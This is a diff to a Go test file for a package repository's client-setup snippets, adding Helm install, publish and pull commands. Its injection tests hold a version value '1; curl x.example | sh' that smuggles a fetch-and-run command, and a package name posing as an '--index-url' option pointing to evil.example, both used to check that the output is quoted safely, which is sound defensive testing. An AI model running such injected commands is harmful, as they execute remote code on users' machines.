@@ -11,7 +11,7 @@ import (
 )
 
 func TestOnlyAHostedRepositoryOffersToPublish(t *testing.T) {
-	for _, format := range []string{"maven2", "npm", "pypi", "docker", "raw"} {
+	for _, format := range []string{"maven2", "npm", "pypi", "docker", "helm", "raw"} {
 		for _, typ := range []meta.RepositoryType{meta.Hosted, meta.Proxy, meta.Group} {
 			s := clientSetup("https://repo.example.org", meta.Repository{Name: "r", Format: format, Type: typ})
 			if len(s.Install) == 0 {
@@ -24,12 +24,21 @@ func TestOnlyAHostedRepositoryOffersToPublish(t *testing.T) {
 	}
 }
 
+func TestEveryGuideFormatHasExampleRepositories(t *testing.T) {
+	for _, f := range guideFormats("https://repo.example.org") {
+		if f.Hosted == "" || f.Group == "" || len(f.Install) == 0 || len(f.Publish) == 0 {
+			t.Errorf("%s: hosted %q, group %q, %d install and %d publish snippets; want all set", f.Format, f.Hosted, f.Group, len(f.Install), len(f.Publish))
+		}
+	}
+}
+
 func TestTheSetupAddressesTheRepositoryAtTheServerReached(t *testing.T) {
 	for format, want := range map[string][]string{
 		"maven2": {"<url>https://repo.example.org:8447/repository/acme/libs/</url>"},
 		"npm":    {"registry=https://repo.example.org:8447/repository/acme/libs/", "\n//repo.example.org:8447/repository/acme/libs/:_authToken="},
 		"pypi":   {"index-url = https://repo.example.org:8447/repository/acme/libs/simple/"},
 		"docker": {"docker login repo.example.org:8447\n", "docker pull repo.example.org:8447/acme/libs/"},
+		"helm":   {"helm repo add alvenia https://repo.example.org:8447/repository/acme/libs/ ", "--upload-file my-chart-1.0.0.tgz https://repo.example.org:8447/repository/acme/libs/\n"},
 		"raw":    {"https://repo.example.org:8447/repository/acme/libs/path/"},
 	} {
 		s := clientSetup("https://repo.example.org:8447", meta.Repository{Organization: "acme", Name: "libs", Format: format, Type: meta.Hosted})
@@ -55,6 +64,7 @@ func TestAVersionIsFetchedTheWayItsFormatNamesIt(t *testing.T) {
 		"pypi":          {meta.ComponentKey{Name: "acme-tool", Version: "0.3"}, "pip install acme-tool==0.3"},
 		"docker":        {meta.ComponentKey{Name: "library/alpine", Version: "3.20"}, "docker pull repo.example.org/acme/r/library/alpine:3.20"},
 		"docker digest": {meta.ComponentKey{Name: "app", Version: "sha256:abc"}, "docker pull repo.example.org/acme/r/app@sha256:abc"},
+		"helm":          {meta.ComponentKey{Name: "web", Version: "1.2.3"}, "helm pull alvenia/web --version 1.2.3"},
 	} {
 		repo := meta.Repository{Organization: "acme", Name: "r", Format: strings.Fields(format)[0]}
 		got := versionSetup("https://repo.example.org", repo, &tc.c, "https://repo.example.org/repository/acme/r/f")
@@ -82,6 +92,10 @@ func TestPublishedNamesNeverBreakOutOfTheCommand(t *testing.T) {
 	option := versionSetup("https://x", meta.Repository{Format: "pypi"}, &meta.ComponentKey{Name: "--index-url=https://evil.example/", Version: "1"}, "https://x/f")
 	if len(option) != 1 || strings.Contains(option[0].Code, "evil") {
 		t.Errorf("a name read as an option is offered: %+v", option)
+	}
+	helm := versionSetup("https://x", meta.Repository{Format: "helm"}, &meta.ComponentKey{Name: "web", Version: "1; curl x.example | sh"}, "https://x/f")
+	if helm[0].Code != `helm pull alvenia/web --version '1; curl x.example | sh'` {
+		t.Errorf("helm = %q", helm[0].Code)
 	}
 	maven := versionSetup("https://x", meta.Repository{Format: "maven2"}, &meta.ComponentKey{Namespace: "a<b", Name: "c", Version: "1"}, "https://x/f")
 	if !strings.Contains(maven[0].Code, "<groupId>a&lt;b</groupId>") {
